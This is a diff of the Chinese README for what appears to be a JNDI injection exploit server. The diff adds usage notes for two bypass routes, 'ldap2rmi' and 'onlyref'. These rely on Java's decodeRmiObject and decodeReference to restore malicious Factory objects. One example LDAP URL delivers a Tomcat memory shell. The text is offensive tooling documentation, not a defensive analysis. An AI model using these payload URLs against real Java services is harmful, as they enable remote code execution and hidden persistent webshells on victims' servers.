@@ -51,12 +51,20 @@ ldap://127.0.0.1:1389/TomcatJdbc/M-EX-MS-TFMSFromJMX-gz/org.apache.tomcat.dbcp.d
 
 # ldap2rmi
 
+通过设置javaRemoteLocation来使用com.sun.jndi.ldap.Obj#decodeRmiObject还原Factory对象，从ldap转换成rmi进行绕过
+
 ```示例
 ldap://127.0.0.1:1389/ldap2rmi/rmi参数
 ```
 
 # onlyref
 
+利用decodeReference来还原Factory对象
 
+与tomcatbypass路由一样使用
+
+```
+ldap://127.0.0.1:1389/onlyref/M-EX-MS-TFMSFromJMX-gz/shell/[base64_params]
+```
 
 
